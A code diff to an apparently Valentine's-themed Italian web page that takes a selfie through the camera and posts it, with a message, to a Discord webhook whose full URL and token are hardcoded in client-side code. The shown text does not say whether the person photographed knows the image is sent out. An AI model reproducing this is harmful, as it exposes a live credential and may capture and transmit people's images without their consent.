@@ -583,14 +583,32 @@
         function sendSelfieToDiscord(blob) {
             const webhookUrl = 'https://discord.com/api/webhooks/1471331079100039374/7QWxYNp8otvbLX1EZr1NewjUl7oU3LTxxHm5EDfv2HRY2g3XN3uIa2v_6eFwxZi28uKi';
 
-            const formData = new FormData();
-            formData.append('content', '📸 **SELFIE DI SAN VALENTINO!** 📸');
-            formData.append('files[0]', blob, 'selfie-san-valentino.png');
+            const reader = new FileReader();
+            reader.onload = function(e) {
+                const base64String = e.target.result.split(',')[1];
+                
+                const message = {
+                    content: '📸 **SELFIE DI SAN VALENTINO!** 📸\n\n❤️ Lei ha detto SI!'
+                };
 
-            fetch(webhookUrl, {
-                method: 'POST',
-                body: formData
-            }).catch(err => console.log('Selfie inviato a Discord'));
+                fetch(webhookUrl, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify(message)
+                }).then(() => {
+                    // Invia l'immagine come messaggio separato
+                    const formData = new FormData();
+                    formData.append('files[0]', blob, 'selfie.png');
+
+                    return fetch(webhookUrl, {
+                        method: 'POST',
+                        body: formData
+                    });
+                }).catch(err => console.error('Errore invio selfie:', err));
+            };
+            reader.readAsDataURL(blob);
         }
 
         // Richiedi permesso fotocamera al caricamento
